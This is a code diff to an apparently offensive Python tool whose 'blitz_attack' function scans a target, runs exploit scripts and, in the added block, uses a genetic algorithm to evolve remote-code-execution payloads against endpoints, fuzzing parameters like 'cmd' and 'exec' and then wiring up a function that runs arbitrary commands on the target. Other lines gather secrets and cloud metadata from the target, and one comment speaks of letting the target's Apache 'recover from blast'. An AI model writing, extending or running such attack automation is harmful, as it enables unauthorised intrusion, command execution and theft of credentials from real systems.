@@ -98,7 +98,7 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
                 *args,
                 stdout=asyncio.subprocess.PIPE, stderr=asyncio.subprocess.PIPE,
             )
-            stdout, _ = await asyncio.wait_for(proc.communicate(), timeout=30)
+            stdout, _ = await asyncio.wait_for(proc.communicate(), timeout=45)
             exploit_data = json.loads(stdout.decode())
             rce = exploit_data.get("rce")
             tested = exploit_data.get("tested", 0)
@@ -157,7 +157,8 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
         _run_port_scan(), _run_exploit_runner(),
         _run_service_check(), _run_waf_detect()
     )
-    _status("Parallel scan phase complete", "92")
+    _status("Parallel scan phase complete, letting target recover...", "92")
+    await asyncio.sleep(2)  # Let target's Apache recover from blast
 
     # Process port scan results
     if not port_scan_data or not isinstance(port_scan_data, dict):
@@ -596,6 +597,41 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
                     })
                     result["secrets"].append(str(sr.cloud_metadata))
         except Exception:
+            pass
+
+    # Evolve novel exploits against discovered endpoints
+    if not exec_fn and go_endpoints:
+        _status("Evolving exploits via genetic algorithm...", "33")
+        try:
+            from engine.exploit_evolution import ExploitEvolution
+            evo = ExploitEvolution()
+            # Use discovered endpoints and all known params
+            evo_params = list(dict.fromkeys(
+                learned_priorities.get("action_params", []) +
+                ["cmd", "action", "module", "fn", "op", "task", "exec",
+                 "id", "q", "input", "file", "name", "data", "command"]
+            ))
+            evo_result = await asyncio.wait_for(
+                evo.evolve(target, port, use_tls, endpoints=go_endpoints,
+                           params=evo_params, max_generations=3, population_size=30,
+                           on_progress=lambda m: _status(f"  {m}", "90")),
+                timeout=20)
+            if evo_result.get("rce_achieved"):
+                bp = evo_result["best_payload"]
+                _status(f"EVOLVED RCE: {bp['dna'][:40]}", "91")
+                result["rce_achieved"] = True
+                result["exploit_used"] = f"Evolved exploit (gen {bp['generation']})"
+                result["findings"].append({"title": f"EVOLVED EXPLOIT: {bp['dna'][:50]}", "severity": "critical"})
+                # Build exec_fn from evolved payload
+                exec_fn = lambda cmd, p=go_endpoints[0], pr=bp.get("param","cmd"): execute_rce(
+                    target, port, p, pr, cmd, use_tls=use_tls)
+            elif evo_result.get("interesting_payloads"):
+                for ip in evo_result["interesting_payloads"][:3]:
+                    result["findings"].append({
+                        "title": f"Evolved payload ({ip['fitness']:.2f}): {ip['dna'][:40]}",
+                        "severity": "medium",
+                    })
+        except (asyncio.TimeoutError, Exception):
             pass
 
     # Creative exploit discovery (novel techniques)
